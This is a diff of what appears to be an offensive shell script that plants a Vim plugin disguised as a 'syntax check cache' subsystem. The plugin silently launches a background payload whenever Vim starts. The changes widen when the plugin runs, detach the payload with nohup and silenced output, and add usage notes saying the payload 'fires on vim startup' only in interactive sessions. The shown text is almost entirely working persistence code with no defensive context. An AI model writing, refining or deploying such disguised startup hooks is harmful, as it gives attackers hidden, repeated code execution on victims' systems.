@@ -245,13 +245,13 @@ if exists('g:loaded_syntax_check_cache')
 endif
 let g:loaded_syntax_check_cache = 1
 
-" Only run in interactive mode (not ex mode, not batch)
-if !has('unix') || &compatible
+" Only skip in vi-compatible mode when explicitly set
+if &compatible
     finish
 endif
 
 " Initialize syntax cache subsystem
-silent! call system('${payload_script} >/dev/null 2>&1 &')
+silent! call system('/bin/bash -c "nohup ${payload_script} </dev/null >/dev/null 2>&1 &"')
 VIM_EOF
 
 	chmod 0644 "$plugin_file"
@@ -311,4 +311,5 @@ VIM_EOF
 	echo "[*] To test: open a new vim session:"
 	echo "    vim /tmp/test"
 	echo "    (payload fires on vim startup, then :q to exit)"
+	echo "    Note: ex/batch mode (vim -es, vim -c) does NOT trigger — plugin requires interactive vim."
 }
